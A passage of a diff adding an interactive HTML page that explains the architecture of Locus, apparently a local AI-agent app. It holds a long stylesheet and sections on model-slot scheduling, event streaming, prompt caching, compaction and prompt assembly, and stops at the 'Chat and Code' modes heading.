@@ -1,0 +1,1494 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>How Locus works</title>
+<style>
+/* Colour carries meaning everywhere on this page:
+   teal = already in the model's cache, yellow = being read or paid for now, pink = needs the user, lilac = background work. */
+:root {
+  --fog: #e3eae8; --paper: #f3f7f5; --ink: #0f282e; --ink-2: #48626a;
+  --petrol: #12343b; --petrol-2: #1c4750; --petrol-3: #2f6570; --line: #b9c8c6;
+  --kept: #45b3a8; --now: #ffc742; --you: #ff7da6; --back: #a9b2ff; --pale: #dcebe8;
+  --display: "Bahnschrift", "DIN Alternate", "Barlow", "Roboto Condensed", system-ui, sans-serif;
+  --body: "Segoe UI Variable Text", "Segoe UI", system-ui, -apple-system, sans-serif;
+  --code: "Cascadia Mono", "Cascadia Code", ui-monospace, Consolas, monospace;
+  --gut: clamp(18px, 5vw, 72px);
+}
+* { box-sizing: border-box; }
+html { scroll-behavior: smooth; }
+body { margin: 0; background: var(--fog); color: var(--ink); font: 17px/1.6 var(--body); }
+h1, h2, h3 { font-family: var(--display); font-weight: 600; line-height: 1.08; margin: 0; text-wrap: balance; }
+h1 { font-size: clamp(40px, 6.6vw, 92px); font-stretch: 78%; letter-spacing: -.01em; }
+h2 { font-size: clamp(30px, 3.6vw, 48px); font-stretch: 82%; }
+h3 { font-size: 21px; font-stretch: 90%; }
+p { margin: 0; max-width: 66ch; }
+code { font-family: var(--code); font-size: .87em; }
+button { font: 600 16px/1.2 var(--display); color: inherit; cursor: pointer; }
+:focus-visible { outline: 3px solid var(--you); outline-offset: 3px; }
+.wrap { max-width: 1320px; margin: 0 auto; padding: 0 var(--gut); }
+section.wrap { padding-top: clamp(72px, 9vw, 128px); }
+section .intro { display: grid; gap: 16px; margin-bottom: 32px; }
+.stage { background: var(--petrol); color: var(--pale); }
+.panel { background: var(--petrol); color: var(--pale); border-radius: 4px 28px 4px 28px; padding: clamp(18px, 2.6vw, 34px); }
+.btn { background: none; border: 2px solid currentColor; border-radius: 99px; padding: 10px 18px; transition: background .15s, color .15s; }
+.btn:hover { background: var(--pale); color: var(--petrol); }
+.btn[aria-pressed="true"], .btn[aria-checked="true"] { background: var(--now); border-color: var(--now); color: var(--ink); }
+.btn:disabled { opacity: .4; cursor: default; background: none; color: inherit; }
+.row { display: flex; flex-wrap: wrap; gap: 10px; align-items: center; }
+
+/* hero */
+.hero { overflow: hidden; }
+.hero .wrap { padding-top: clamp(40px, 6vw, 84px); display: grid; gap: 24px; }
+.hero h1 { max-width: 13ch; color: #fff; }
+.hero p { font-size: 19px; max-width: 58ch; }
+#deck { display: block; width: 100%; height: clamp(300px, 34vw, 460px); margin-top: 8px; }
+.speed { padding-bottom: 44px; display: flex; flex-wrap: wrap; gap: 8px 36px; font-family: var(--display); font-size: 18px; }
+.speed span { opacity: .45; transition: opacity .25s; display: flex; align-items: center; gap: 10px; }
+.speed span::before { content: ""; width: 22px; height: 14px; background: var(--c); }
+.speed span.on { opacity: 1; }
+
+/* map */
+.mapbox { overflow-x: auto; }
+#map { display: block; width: 100%; min-width: 860px; height: auto; font-family: var(--display); }
+#map .frame { fill: none; stroke: var(--petrol-3); stroke-width: 2; stroke-dasharray: 3 7; stroke-linecap: round; }
+#map .edge { fill: none; stroke: var(--petrol-3); stroke-width: 4; stroke-linejoin: round; transition: stroke .3s; }
+#map .edge.on { stroke: var(--now); }
+#map.bg .edge.on { stroke: var(--back); }
+#map .node rect.body { fill: var(--petrol-2); stroke: var(--petrol-3); stroke-width: 2; transition: fill .3s, stroke .3s; }
+#map .node text { fill: var(--pale); transition: fill .3s; }
+#map .node .t { font-size: 19px; font-weight: 600; }
+#map .node .s, #map .lab { font-size: 14px; fill: #a8c4c2; }
+#map .node.on rect.body { fill: var(--now); stroke: var(--now); }
+#map.bg .node.on rect.body { fill: var(--back); stroke: var(--back); }
+#map .node.on text { fill: var(--ink); }
+#map .chip { fill: var(--petrol); stroke: none; }
+#map .node.on .chip { fill: rgba(255,255,255,.4); }
+#map .node.on .chiptext { fill: var(--ink); }
+#map .chiptext { font-size: 13px; }
+#packet { fill: #fff; stroke: var(--ink); stroke-width: 3; opacity: 0; }
+.tell { display: grid; grid-template-columns: minmax(0, 1fr) auto; gap: 24px; align-items: start; margin-top: 22px; min-height: 172px; }
+.tell h3 { color: #fff; font-size: 26px; margin-bottom: 8px; }
+.tell .src { margin-top: 10px; color: #a8c4c2; font-size: 15px; }
+.ticks { display: flex; gap: 5px; margin-top: 20px; }
+.ticks button { flex: 1; height: 24px; padding: 0; border: 0; background: none; position: relative; }
+.ticks button::after { content: ""; position: absolute; inset: 9px 0; background: var(--petrol-3); transition: background .2s; }
+.ticks button.done::after { background: var(--kept); }
+.ticks button.now::after { background: var(--now); }
+
+/* prompt */
+#tape { display: flex; height: 96px; background: var(--petrol-2); position: relative; margin-top: 46px; }
+.seg { position: relative; height: 100%; background: var(--kept); border-right: 2px solid var(--petrol); overflow: hidden; transition: width .5s; min-width: 3px; flex: none; }
+.seg i { position: absolute; inset: 0; background: var(--now); transform-origin: right; transform: scaleX(0); }
+.seg b { position: absolute; left: 8px; top: 8px; font: 600 15px/1.15 var(--display); color: var(--ink); white-space: nowrap; }
+#tape::after { content: "Tools and instructions"; position: absolute; left: 0; top: calc(100% + 6px); font: 15px/1.2 var(--display); }
+.mark { position: absolute; top: -34px; bottom: 0; border-left: 2px dashed var(--pale); padding-left: 6px; font: 15px/1 var(--display); pointer-events: none; }
+.read { display: grid; grid-template-columns: auto 1fr; gap: 8px 32px; align-items: center; margin: 48px 0 0; min-height: 88px; }
+.read .big { font: 600 52px/1 var(--display); font-stretch: 80%; color: var(--now); font-variant-numeric: tabular-nums; min-width: 4.2ch; }
+.keys { display: grid; grid-template-columns: repeat(auto-fit, minmax(240px, 1fr)); gap: 18px 36px; margin-top: 32px; }
+.keys h3 { margin-bottom: 4px; }
+.keys p { font-size: 16px; color: var(--ink-2); }
+
+/* scheduler */
+#line { display: block; width: 100%; height: 210px; }
+.sched { display: grid; grid-template-columns: 1fr 1fr; gap: 20px 40px; margin-top: 18px; }
+.queue { display: flex; flex-wrap: wrap; gap: 8px; min-height: 38px; align-items: center; }
+.job { padding: 5px 14px; border-radius: 99px; color: var(--ink); font: 600 15px/1.4 var(--display); background: var(--back); }
+.job.you { background: var(--now); }
+
+/* modes */
+.venn { display: grid; grid-template-columns: 7fr 8fr 10fr; gap: 10px; }
+.venn > div { padding: 18px; border-radius: 4px; background: var(--paper); transition: background .35s, color .35s, opacity .35s; }
+.venn > div.on { background: var(--petrol); color: var(--pale); }
+.venn > div:not(.on) { opacity: .62; }
+.venn h3 { margin-bottom: 14px; }
+.venn ul { list-style: none; margin: 0; padding: 0; display: flex; flex-wrap: wrap; gap: 6px; }
+.venn li { font: 14px/1.3 var(--code); padding: 5px 8px; border: 1px solid currentColor; border-radius: 3px; }
+.facts { width: 100%; border-collapse: collapse; margin-top: 28px; }
+.facts th, .facts td { text-align: left; padding: 11px 14px 11px 0; border-top: 1px solid var(--line); vertical-align: top; width: 38%; transition: background .3s; }
+.facts th:first-child { width: 24%; }
+.facts thead th { border: 0; font: 600 19px/1.2 var(--display); }
+.facts tbody th { font-weight: 600; }
+.facts td { color: var(--ink-2); }
+.facts .on { color: var(--ink); box-shadow: inset 0 0 0 99px rgba(255,199,66,.32); padding-left: 12px; }
+
+/* gate */
+.gate { display: grid; grid-template-columns: minmax(250px, 5fr) 7fr; gap: 44px; }
+.gate fieldset { border: 0; margin: 0 0 24px; padding: 0; }
+.gate legend { font: 600 19px/1.2 var(--display); padding: 0; margin-bottom: 10px; }
+.reqs { display: grid; gap: 4px; }
+.reqs button { text-align: left; font: 15px/1.3 var(--code); background: none; border: 0; border-left: 5px solid var(--petrol-3); padding: 8px 12px; }
+.reqs button:hover { background: var(--petrol-2); }
+.reqs button[aria-checked="true"] { border-color: var(--now); background: var(--petrol-2); color: #fff; }
+.modes .btn { padding: 7px 14px; font-size: 15px; }
+#gates { list-style: none; margin: 0; padding: 0 0 0 44px; position: relative; }
+#gates::before { content: ""; position: absolute; left: 13px; top: 10px; bottom: 10px; width: 4px; background: var(--petrol-3); }
+#gates li { height: 48px; display: flex; align-items: center; gap: 14px; border-bottom: 1px solid var(--petrol-2); opacity: .55; transition: opacity .2s; }
+#gates li b { font: 600 18px/1.1 var(--display); flex: 0 0 170px; }
+#gates li span { font-size: 15px; line-height: 1.25; }
+#gates li.passed { opacity: .9; }
+#gates li.hit { opacity: 1; color: #fff; }
+#ball { position: absolute; left: 3px; top: 12px; width: 24px; height: 24px; border-radius: 50%; background: #fff; transition: background .2s; }
+#verdict { margin-top: 18px; padding: 14px 18px; color: var(--ink); background: var(--pale); min-height: 78px; border-radius: 4px 18px 4px 18px; }
+#verdict b { font: 600 23px/1.2 var(--display); display: block; }
+#verdict.allow { background: var(--kept); } #verdict.ask { background: var(--you); } #verdict.deny { background: #fff; }
+
+/* memory */
+#fuse { width: 100%; min-width: 720px; display: block; font-family: var(--display); }
+.two { display: grid; grid-template-columns: 1fr 1fr; gap: 20px 56px; margin-bottom: 32px; }
+.two p { margin-top: 6px; }
+
+/* walls, code */
+.walls { display: grid; grid-template-columns: repeat(auto-fit, minmax(290px, 1fr)); gap: 26px 44px; margin: 0; }
+.walls dt { font: 600 21px/1.2 var(--display); }
+.walls dd { margin: 5px 0 0; color: var(--ink-2); font-size: 16px; }
+#tree { position: relative; height: 520px; }
+#tree button { position: absolute; border: 2px solid var(--fog); border-radius: 0; text-align: left; padding: 9px 10px; overflow: hidden; display: flex; flex-direction: column; align-items: flex-start; font-size: 16px; }
+#tree button small { font: 14px/1.3 var(--body); opacity: .85; }
+#tree button[aria-pressed="true"] { background: var(--now) !important; color: var(--ink) !important; }
+#treeinfo { min-height: 84px; margin-top: 16px; }
+footer.wrap { padding-top: 72px; padding-bottom: 56px; color: var(--ink-2); font-size: 15px; }
+@media (max-width: 820px) {
+  .tell, .gate, .two, .sched { grid-template-columns: 1fr; }
+  .venn { grid-template-columns: 1fr; }
+  #gates li { height: auto; min-height: 60px; } #gates li b { flex-basis: 112px; font-size: 16px; }
+  .facts { font-size: 15px; } #tree { height: 760px; }
+  .read { grid-template-columns: 1fr; }
+}
+/* developer sections */
+.toc { background: var(--petrol-2); color: var(--pale); position: sticky; top: 0; z-index: 5; overflow-x: auto; }
+.toc div { display: flex; gap: 17px; padding-top: 11px; padding-bottom: 11px; white-space: nowrap; font: 600 16px/1.3 var(--display); }
+.toc a { color: inherit; text-decoration: none; } .toc a:hover { text-decoration: underline; text-underline-offset: 4px; }
+section { scroll-margin-top: 0; }
+.srcs { margin-top: 18px; font-size: 15px; color: var(--ink-2); max-width: none; }
+.srcs a { color: var(--ink); font: 14px/1.6 var(--code); margin-right: 16px; white-space: nowrap; }
+.panel .btn.small { padding: 7px 14px; font-size: 15px; }
+.cap { font: 600 19px/1.2 var(--display); margin: 0 0 10px; color: #fff; }
+pre { margin: 0; font: 14px/1.55 var(--code); white-space: pre-wrap; overflow-wrap: anywhere; }
+
+.ev { display: grid; grid-template-columns: minmax(0, 1.12fr) minmax(0, 1fr) minmax(0, 1fr); gap: 26px; margin-top: 24px; }
+#code { counter-reset: l; }
+#code div { font: 13.5px/1.5 var(--code); padding: 3px 8px; white-space: pre-wrap; border-left: 5px solid transparent; color: #a8c4c2; transition: background .15s; }
+#code div.on { background: var(--now); color: var(--ink); border-color: #fff; }
+#wire { height: 470px; overflow-y: auto; background: var(--petrol-2); padding: 8px 0; scrollbar-width: thin; }
+#wire div { display: grid; grid-template-columns: 34px 1fr; font: 13px/1.4 var(--code); padding: 3px 10px 3px 4px; }
+#wire div span:first-child { text-align: right; padding-right: 10px; color: #a8c4c2; }
+#wire div.new { background: var(--now); color: var(--ink); } #wire div.new span { color: var(--ink); }
+#wire div.unseen { opacity: .5; }
+#wire small { font-size: 12.5px; opacity: .8; display: block; overflow-wrap: anywhere; }
+#draft { height: 470px; overflow-y: auto; background: var(--paper); color: var(--ink); padding: 14px; display: grid; gap: 10px; align-content: start; scrollbar-width: thin; }
+#draft.off { filter: grayscale(1); opacity: .35; }
+#draft .p { font-size: 15px; line-height: 1.45; } #draft .reasoning { color: var(--ink-2); border-left: 3px solid var(--line); padding-left: 10px; }
+#draft .tool { font: 13px/1.45 var(--code); padding: 8px 10px; background: var(--fog); border-left: 5px solid var(--now); overflow-wrap: anywhere; }
+#draft .tool.done { border-color: var(--kept); } #draft .tool.waiting { border-color: var(--you); background: #ffe3ec; }
+#draft .steer { background: var(--now); padding: 7px 10px; }
+.state { display: flex; flex-wrap: wrap; gap: 6px 26px; margin-top: 18px; font: 600 16px/1.4 var(--display); }
+.state i { display: inline-block; width: 13px; height: 13px; border-radius: 50%; background: var(--petrol-3); margin-right: 8px; }
+.state .slot i { background: var(--now); } .state .wait i { background: var(--you); } .state .live i { background: var(--kept); }
+
+.anat { display: grid; grid-template-columns: minmax(0, 5fr) minmax(0, 7fr); gap: 32px; margin-top: 22px; }
+#blocks { display: grid; gap: 4px; align-content: start; }
+#blocks button { text-align: left; border: 0; padding: 10px 14px; background: var(--kept); color: var(--ink); display: flex; justify-content: space-between; gap: 12px; }
+#blocks button.fresh { background: var(--now); } #blocks button.made { background: #fff; }
+#blocks button[aria-pressed="true"] { box-shadow: inset 8px 0 0 var(--ink); padding-left: 22px; }
+#blocks small { font: 14px/1.4 var(--body); }
+#inside { background: var(--petrol-2); padding: 18px; min-height: 340px; }
+
+.pipe { display: grid; grid-template-columns: repeat(7, 1fr); min-width: 860px; margin: 26px 0 0; position: relative; padding-top: 46px; }
+.pipe::before { content: ""; position: absolute; left: 0; right: 0; top: 16px; height: 10px; background: var(--petrol-3); }
+.pipe div { padding-right: 14px; opacity: .55; transition: opacity .2s; } .pipe div.on { opacity: 1; }
+.pipe b { font: 600 18px/1.15 var(--display); display: block; } .pipe small { font: 13px/1.4 var(--code); }
+#pod { position: absolute; top: 5px; left: 0; width: 32px; height: 32px; border-radius: 50%; background: #fff; opacity: 1; padding: 0; transition: left .38s cubic-bezier(.5,0,.4,1), background .2s; }
+#plog { margin-top: 24px; display: grid; gap: 6px; min-height: 210px; align-content: start; }
+#plog p { font-size: 16px; max-width: 90ch; } #plog pre { background: var(--petrol-2); padding: 12px 14px; border-left: 5px solid var(--kept); } #plog pre.bad { border-color: var(--you); }
+#gantt { display: block; width: 100%; height: 300px; margin-top: 16px; }
+
+#mtree { display: block; width: 100%; min-width: 760px; height: auto; font-family: var(--display); }
+#mtree .n { cursor: pointer; } #mtree .n rect { fill: var(--petrol-3); transition: fill .25s; } #mtree .n.on rect { fill: var(--kept); } #mtree .n.leaf rect { fill: var(--now); }
+#mtree .n text { fill: #fff; font-size: 16px; font-weight: 600; } #mtree .n.on text { fill: var(--ink); }
+#mtree path { fill: none; stroke: var(--petrol-3); stroke-width: 4; } #mtree path.on { stroke: var(--kept); }
+#mpath { margin-top: 12px; }
+
+.db { display: grid; grid-template-columns: minmax(0, 7fr) minmax(0, 5fr); gap: 32px; }
+#tables { position: relative; display: grid; grid-template-columns: repeat(3, 1fr); gap: 26px 44px; align-content: start; }
+#tables svg { position: absolute; inset: 0; width: 100%; height: 100%; pointer-events: none; overflow: visible; }
+#tables path { fill: none; stroke: var(--now); stroke-width: 3; } #tables path.soft { stroke: var(--back); stroke-dasharray: 7 6; }
+#tables button { position: relative; background: var(--petrol-2); color: var(--pale); border: 2px solid var(--petrol-3); padding: 9px 10px; text-align: left; font: 14px/1.3 var(--code); overflow-wrap: anywhere; }
+#tables button.rel { border-color: var(--pale); } #tables button[aria-pressed="true"] { background: var(--now); border-color: var(--now); color: var(--ink); }
+#cols { font: 14px/1.4 var(--code); border-collapse: collapse; width: 100%; margin-top: 12px; }
+#cols td { padding: 4px 12px 4px 0; border-top: 1px solid var(--petrol-2); vertical-align: top; } #cols td + td { color: #a8c4c2; }
+
+.trees { display: grid; grid-template-columns: 90px repeat(3, 1fr); gap: 8px 16px; margin: 24px 0; min-width: 560px; align-items: center; }
+.trees code { font-size: 14px; } .trees .f { padding: 13px 14px; font: 600 16px/1.2 var(--display); color: var(--ink); background: var(--kept); transition: background .4s, transform .4s; }
+.trees .f.ch { background: var(--now); } .trees .f.usr { background: var(--you); } .trees .f.pop { transform: scale(1.06); } .trees .f.none { background: var(--petrol-2); color: var(--pale); }
+
+.ref { display: grid; grid-template-columns: repeat(auto-fit, minmax(min(100%, 440px), 1fr)); gap: 40px 56px; }
+.ref table { border-collapse: collapse; width: 100%; font-size: 15px; } .ref td { padding: 7px 14px 7px 0; border-top: 1px solid var(--line); vertical-align: top; overflow-wrap: anywhere; }
+.ref td:first-child { width: 46%; } .ref h3 { margin-bottom: 12px; } .ref ol { margin: 0; padding-left: 22px; } .ref li { padding: 4px 0; }
+@media (max-width: 980px) { .ev, .anat, .db { grid-template-columns: 1fr; } #wire, #draft { height: 320px; } #tables { gap: 18px 20px; } }
+@media (max-width: 560px) { #tables { grid-template-columns: 1fr 1fr; } }
+#kMsg { flex: 1 1 300px; min-width: 0; font: 17px/1.3 var(--body); padding: 11px 14px; border: 2px solid var(--petrol-3); background: var(--paper); color: var(--ink); }
+#kGrid { display: grid; grid-template-columns: repeat(auto-fill, minmax(215px, 1fr)); gap: 8px; margin: 22px 0; }
+#kGrid div { background: var(--petrol-2); padding: 11px 13px; border-left: 6px solid var(--petrol-3); transition: background .25s, color .25s, opacity .25s; }
+#kGrid b { font: 600 17px/1.2 var(--display); display: block; } #kGrid small { font-size: 14px; line-height: 1.35; display: block; margin-top: 4px; }
+#kGrid .off { opacity: .38; } #kGrid .hint { background: var(--now); color: var(--ink); border-color: #fff; } #kGrid .found { background: var(--back); color: var(--ink); border-color: #fff; } #kGrid .used { background: var(--kept); color: var(--ink); border-color: #fff; }
+#kFlow { list-style: none; margin: 0; padding: 0; display: grid; gap: 10px; min-height: 400px; align-content: start; }
+#kFlow li { display: grid; grid-template-columns: 150px minmax(0, 1fr); gap: 16px; } #kFlow li > b { font: 600 17px/1.3 var(--display); padding-top: 9px; }
+#kFlow pre { background: var(--petrol-2); padding: 10px 14px; }
+@media (max-width: 820px) { #kFlow li { grid-template-columns: 1fr; gap: 2px; } }
+.tb { display: grid; grid-template-columns: 190px minmax(0, 1fr); gap: 34px; }
+#tList h4 { font: 600 16px/1.2 var(--display); margin: 14px 0 6px; color: #fff; } #tList h4:first-child { margin-top: 0; }
+#tList button { display: block; width: 100%; text-align: left; font: 14px/1.3 var(--code); background: none; border: 0; border-left: 4px solid var(--petrol-3); padding: 5px 10px; }
+#tList button:hover { background: var(--petrol-2); } #tList button[aria-pressed="true"] { background: var(--now); color: var(--ink); border-color: #fff; }
+.tbhead { display: flex; flex-wrap: wrap; align-items: baseline; gap: 4px 18px; } .tbhead h3 { font: 600 26px/1.2 var(--code); color: #fff; } #tMeta { font-size: 15px; color: #a8c4c2; }
+#tJob { margin: 6px 0 18px; }
+.tbstage { position: relative; height: 330px; background: var(--fog); color: var(--ink); overflow: hidden; display: grid; place-items: center; padding: 18px; }
+.tbstage > .scene { width: 100%; height: 100%; display: flex; gap: 22px; align-items: center; justify-content: center; }
+.tbsay { display: flex; justify-content: space-between; align-items: flex-start; gap: 20px; margin-top: 16px; min-height: 84px; } .tbsay .row { flex-wrap: nowrap; }
+.tbdots { display: flex; gap: 5px; margin: 4px 0 18px; } .tbdots i { flex: 1; height: 6px; background: var(--petrol-3); } .tbdots i.done { background: var(--kept); } .tbdots i.now { background: var(--now); }
+.tbio { display: grid; grid-template-columns: 1fr 1fr; gap: 18px; } .tbio b { font: 600 16px/1.2 var(--display); display: block; margin-bottom: 6px; }
+.tbio pre { background: var(--petrol-2); padding: 11px 13px; min-height: 148px; border-left: 6px solid var(--now); font-size: 13px; } #tRead { border-color: var(--kept); }
+#tShow details { margin-top: 16px; } #tShow summary { cursor: pointer; font: 600 16px/1.3 var(--display); } #tTold { margin-top: 8px; font-size: 13px; }
+/* props of the small scenes */
+.doc { background: #fff; padding: 12px 0; font: 14px/1.7 var(--code); width: min(440px, 100%); max-height: 100%; overflow: hidden; }
+.doc h5 { margin: 0 14px 6px; font: 600 15px/1.3 var(--display); } .doc div { padding: 0 14px; white-space: pre; overflow: hidden; text-overflow: ellipsis; }
+.doc .hit { background: var(--now); } .doc .add { background: #b9e6df; } .doc .del { background: #ffc9da; text-decoration: line-through; } .doc .dim { opacity: .35; } .doc .big { font: 600 17px/1.6 var(--display); }
+.shell { background: var(--ink); color: var(--pale); font: 14px/1.65 var(--code); padding: 14px 18px; width: min(500px, 100%); min-height: 150px; white-space: pre-wrap; } .shell em { font-style: normal; color: var(--now); }
+.ask { background: #fff; border-top: 8px solid var(--you); padding: 16px 20px; width: min(400px, 100%); font-size: 16px; line-height: 1.45; } .ask b { font: 600 19px/1.25 var(--display); display: block; margin-bottom: 8px; }
+.ask span { display: block; border: 2px solid var(--ink); padding: 6px 12px; margin-top: 7px; font: 600 15px/1.3 var(--display); } .ask span.go { background: var(--kept); }
+.win { background: #fff; border: 3px solid var(--ink); width: 380px; max-width: 100%; height: 268px; position: relative; overflow: hidden; flex: none; } .win.phone { width: 158px; } .win.small { width: 240px; height: 215px; }
+.win > header { background: var(--ink); color: var(--pale); font: 13px/1.2 var(--code); padding: 6px 10px; white-space: nowrap; overflow: hidden; }
+.win .pg { padding: 12px 14px; font-size: 14px; } .win .pg b { font: 600 20px/1.2 var(--display); display: block; margin-bottom: 9px; }
+.win .el { display: inline-block; border: 2px solid var(--ink); padding: 5px 10px; font: 600 14px/1.2 var(--display); position: relative; margin: 0 6px 12px 0; } .win .el.fill { background: var(--kept); } .win .el.wide { width: 420px; }
+.win .el i { position: absolute; right: -8px; top: -10px; background: var(--now); font: 600 12px/1 var(--code); padding: 3px 4px; } .win .bad { background: #ffc9da; padding: 6px 9px; font-size: 13px; }
+.cur { position: absolute; width: 20px; height: 20px; border-radius: 50%; background: var(--you); border: 3px solid #fff; box-shadow: 0 0 0 2px var(--ink); z-index: 3; }
+.lbl { font: 600 15px/1.3 var(--display); text-align: center; } .col { display: grid; gap: 8px; justify-items: center; max-width: 100%; }
+.pipey { display: flex; flex-wrap: wrap; gap: 10px 26px; justify-content: center; } .pipey span { position: relative; background: #fff; padding: 11px 15px; font: 600 16px/1.25 var(--display); opacity: .4; } .pipey span.ok { background: var(--kept); opacity: 1; } .pipey span.at { background: var(--now); opacity: 1; } .pipey span.no { background: var(--you); opacity: 1; }
+.pipey span + span::before { content: ""; position: absolute; left: -26px; top: 50%; width: 26px; height: 4px; background: var(--ink); }
+.bars { display: flex; align-items: flex-end; gap: 14px; height: 170px; border-bottom: 4px solid var(--ink); padding: 0 10px; } .bars i { width: 42px; background: var(--kept); } .bars i.t { background: var(--now); }
+@media (max-width: 820px) { .tb { grid-template-columns: 1fr; gap: 22px; } #tList { display: flex; overflow-x: auto; gap: 4px; padding-bottom: 6px; } #tList h4 { display: none; } #tList button { width: auto; white-space: nowrap; background: var(--petrol-2); } .tbio { grid-template-columns: 1fr; } .tbio pre { min-height: 90px; } .tbsay { flex-direction: column; min-height: 150px; } .tbstage { height: 340px; padding: 12px; } .win { width: 100%; } .tbstage > .scene { gap: 10px; } .win.small { width: 48%; } .pipey { gap: 8px 18px; } .pipey span { padding: 8px 10px; font-size: 14px; } .pipey span + span::before { width: 18px; left: -18px; } }
+.tb > * { min-width: 0; } #tList button { min-width: 0; }
+@media (max-width: 820px) { #tList button { flex: none; } }
+.tbstage { grid-template-columns: minmax(0, 1fr); } .scene > * { min-width: 0; }
+@media (max-width: 820px) { .bars { gap: 6px; padding: 0 4px; } .bars i { width: 26px; } }
+@media (max-width: 820px) { .col { flex: 1 1 0; } .win.small { width: 100%; } .col .lbl { min-height: 40px; } .win.small .pg { padding: 10px 8px; } }
+@media (prefers-reduced-motion: reduce) { * { transition: none !important; scroll-behavior: auto !important; } }
+</style>
+</head>
+<body>
+
+<header class="stage hero">
+  <div class="wrap">
+    <h1>Everything in Locus waits for one slot</h1>
+    <p>Qwen4-35B runs on an 8 GB laptop GPU and works on one text at a time. Text it already holds costs almost nothing, new text is quick to read, and every word it writes is slow. The architecture follows from those three speeds.</p>
+  </div>
+  <canvas id="deck" role="img" aria-label="A tape machine. The prompt runs under a single reading head: quickly through text the model already holds, slower through new text, slowest while the answer is written."></canvas>
+  <div class="wrap speed" style="padding-top:0" id="speeds">
+    <span style="--c:var(--kept)">Already held, not read again</span>
+    <span style="--c:var(--now)">New text, about 850 tokens a second</span>
+    <span style="--c:#fff">The answer, 30 to 41 tokens a second</span>
+  </div>
+</header>
+<nav class="toc" aria-label="Sections"><div class="wrap"><a href="#journey">Map</a><a href="#events">Events</a><a href="#prompt">Cache</a><a href="#anatomy">Prompt</a><a href="#scheduler">Scheduler</a><a href="#modes">Modes</a><a href="#tools">Tools</a><a href="#skills">Skills</a><a href="#calls">Tool calls</a><a href="#permissions">Permissions</a><a href="#undo">Undo</a><a href="#memory">Memory</a><a href="#messages">Branches</a><a href="#schema">Database</a><a href="#walls">Security</a><a href="#reference">Reference</a><a href="#source">Source</a></div></nav>
+
+<main>
+<section class="wrap" id="journey">
+  <div class="intro">
+    <h2>Follow a message through the system</h2>
+    <p>One Node process holds the kernel. The browser only sends messages and draws events, so closing the tab never stops an answer. Pick a journey, then play it or click through the steps.</p>
+  </div>
+  <div class="panel">
+    <div class="row" id="trips" role="radiogroup" aria-label="Journey"></div>
+    <div class="mapbox" tabindex="0" aria-label="System map"><svg id="map" viewBox="0 0 1200 600" role="img" aria-label="Map of the browser, the kernel's parts, the database, the model slot and the tools"></svg></div>
+    <div class="ticks" id="ticks"></div>
+    <div class="tell">
+      <div aria-live="polite" id="tell"></div>
+      <div class="row"><button class="btn" id="prev">Back</button><button class="btn" id="play">Play</button><button class="btn" id="next">Next</button></div>
+    </div>
+  </div>
+</section>
+
+<section class="wrap" id="events">
+  <div class="intro">
+    <h2>One run, event by event</h2>
+    <p><code>executeRun()</code> emits AG-UI style events. <code>Run.emit()</code> numbers each one, keeps it, folds it into the server's draft and sends it over SSE. The browser folds the same events with the same <code>applyEvent()</code>, which is the function running on this page.</p>
+    <p>Close the tab halfway: the run goes on, and reopening replays everything after <code>Last-Event-ID</code>.</p>
+  </div>
+  <div class="panel">
+    <div class="row"><button class="btn" id="eRun">Run</button><button class="btn" id="eStep">Next event</button><button class="btn" id="eTab">Close the tab</button></div>
+    <div class="state" id="eState" aria-live="off"></div>
+    <div class="ev">
+      <div><p class="cap">executeRun, shortened</p><div id="code"></div></div>
+      <div><p class="cap">Events kept on the server</p><div id="wire" tabindex="0" aria-label="Events"></div></div>
+      <div><p class="cap">Draft in the browser</p><div id="draft" tabindex="0" aria-label="Message built from the events"></div></div>
+    </div>
+  </div>
+  <p class="srcs" data-src="server/agent/loop.ts server/agent/runs.ts server/http.ts shared/protocol.ts shared/reducer.ts web/api.ts"></p>
+</section>
+
+<section class="wrap" id="prompt">
+  <div class="intro">
+    <h2>The prompt only ever grows at the end</h2>
+    <p>The model server keeps the longest stretch of text that matches what it read last time. Change something near the front and everything after it is read again. Try both kinds of change.</p>
+  </div>
+  <div class="panel">
+    <div class="row" id="acts">
+      <button class="btn" data-a="send">Send the next message</button>
+      <button class="btn" data-a="tool">Add a large tool result</button>
+      <button class="btn" data-a="effort">Change thinking effort</button>
+      <button class="btn" data-a="clock">Put the time in the instructions</button>
+      <button class="btn" data-a="compact">Compact now</button>
+    </div>
+    <div id="tape"></div>
+    <div class="read"><div class="big" id="secs">0.0 s</div><p id="why" aria-live="polite">The bar is the 64K window. Teal is held by the model, yellow has to be read. Times assume 850 tokens a second.</p></div>
+  </div>
+  <div class="keys">
+    <div><h3>At 60%, during a run</h3><p>Old tool results are cleared in one batch. The newest 8 stay, and so do loaded skills.</p></div>
+    <div><h3>At 70%, after a reply</h3><p>Older messages become a summary while nobody is waiting. You still see the originals and can undo it.</p></div>
+    <div><h3>At 80%, during a run</h3><p>The work so far is folded into a summary, and your request is repeated word for word.</p></div>
+  </div>
+  <p class="srcs" data-src="server/agent/loop.ts server/agent/usage.ts server/agent/effort.ts server/config.ts"></p>
+</section>
+
+<section class="wrap" id="anatomy">
+  <div class="intro">
+    <h2>What the model is actually sent</h2>
+    <p>The order is fixed by Qwen4's chat template: effort, tools, system text, history. <code>assemble()</code> only adds each message's stored <code>llm</code> column after the frozen <code>system_snapshot</code>. Select a block to read it.</p>
+  </div>
+  <div class="panel">
+    <div class="row" id="turns" role="radiogroup" aria-label="Moment"></div>
+    <div class="anat"><div id="blocks"></div><div id="inside"></div></div>
+  </div>
+  <p class="srcs" data-src="server/agent/context.ts server/agent/prompt.ts server/agent/ondemand.ts server/llm/provider.ts"></p>
+</section>
+
+<section class="wrap" id="scheduler">
+  <div class="intro">
+    <h2>You always go first</h2>
+    <p>Naming a chat, saving memories and compacting also need the model. The scheduler lets them in only when no run is active and you have not typed for 4 seconds. If you send a message while one is running, it is stopped and queued again.</p>
+  </div>
+  <div class="panel">
+    <div class="row"><button class="btn" id="sType">Type</button><button class="btn" id="sSend">Send a message</button><button class="btn" id="sJob">Queue background work</button></div>
+    <canvas id="line" role="img" aria-label="Timeline of typing and of what holds the slot"></canvas>
+    <div class="sched"><div><h3>Waiting</h3><div class="queue" id="queue"></div></div><div><h3>What the scheduler is doing</h3><p id="slog" aria-live="polite"></p></div></div>
+  </div>
+  <p class="srcs" data-src="server/llm/scheduler.ts server/agent/reflect.ts"></p>
+</section>
+
+<section class="wrap" id="modes">
+  <div class="intro">
+    <h2>Chat and Code are two profiles on one loop</h2>
